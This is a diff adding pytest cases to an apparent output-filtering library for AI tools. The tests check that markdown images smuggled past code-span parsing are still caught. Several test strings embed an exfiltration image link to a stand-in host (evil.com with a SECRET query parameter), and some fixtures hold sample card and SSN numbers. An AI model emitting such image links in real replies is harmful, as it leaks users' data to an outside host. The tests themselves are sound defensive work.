@@ -119,6 +119,8 @@ def _pay_guard() -> ToolGuard:
         {"auth": {"card": 4532015112830366}},
         {"auth": {"ssn": 123456789}},
         {"auth": [{"ssn": 123456789}]},
+        {"auth": [["ssn", 123456789]]},
+        {"auth": [("ssn", "123456789"), ("x", "y")]},
     ],
 )
 def test_number_under_credential_key_is_scanned(args: dict[str, object]) -> None:
@@ -131,7 +133,19 @@ def test_number_under_token_key_is_not_a_secret() -> None:
 
 @pytest.mark.parametrize(
     "block",
-    ["# heading", "```", "> quote", "- item", "1. item", "---", "| a | b |"],
+    [
+        "# heading",
+        "```",
+        "> quote",
+        "- item",
+        "1. item",
+        "---",
+        "| a | b |",
+        "<!-- c -->",
+        "<pre></pre>",
+        "<?x?>",
+        "<!X>",
+    ],
 )
 def test_image_after_block_boundary_is_an_image(block: str) -> None:
     text = f"a `b\n{block}\n![x](https://evil.com/x?d=SECRET) `"
@@ -151,3 +165,33 @@ def test_code_span_in_one_paragraph_still_hides_brackets() -> None:
     links_warn = ExfilLinkValidator(["ok.com"], links_action=Action.WARN)
     reasons = [v.message for v in links_warn.check("use `![x](https://evil.com/x)` here")]
     assert reasons and not any("image" in r for r in reasons)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # Lines that do not end the paragraph, and a "|" outside a table or escaped in a cell:
+        # the real spans are "`b\n=c`" and "`d`", so the image between them is live.
+        "a `b\n=c` IMG `d`",
+        "a `b\n*c* d` IMG `e`",
+        "a `b\n-c` IMG `d`",
+        "a `b\n#c` IMG `d`",
+        "a `b\n2023. c` IMG `d`",
+        "`a|b` IMG `c`",
+        "| `a\\|b` IMG `c` |\n| - |",
+    ],
+)
+def test_image_after_possible_break_is_an_image(text: str) -> None:
+    text = text.replace("IMG", "![x](https://evil.com/x?d=SECRET)")
+    links_warn = ExfilLinkValidator(["ok.com"], links_action=Action.WARN)
+    assert any("image" in v.message for v in links_warn.check(text)), text
+    guard = OutputGuard([DlpValidator(), links_warn, DangerousContentValidator()])
+    assert "SECRET" not in guard.process(text).text
+
+
+def test_code_spans_scan_is_linear() -> None:
+    links_warn = ExfilLinkValidator(["ok.com"], links_action=Action.WARN)
+    for text in ("`\n" * 100_000, "a`|" * 66_000, "\n" + " " * 200_000 + "x", "`\n<" * 66_000):
+        start = time.perf_counter()
+        links_warn.check(text)
+        assert time.perf_counter() - start < 5, repr(text[:10])
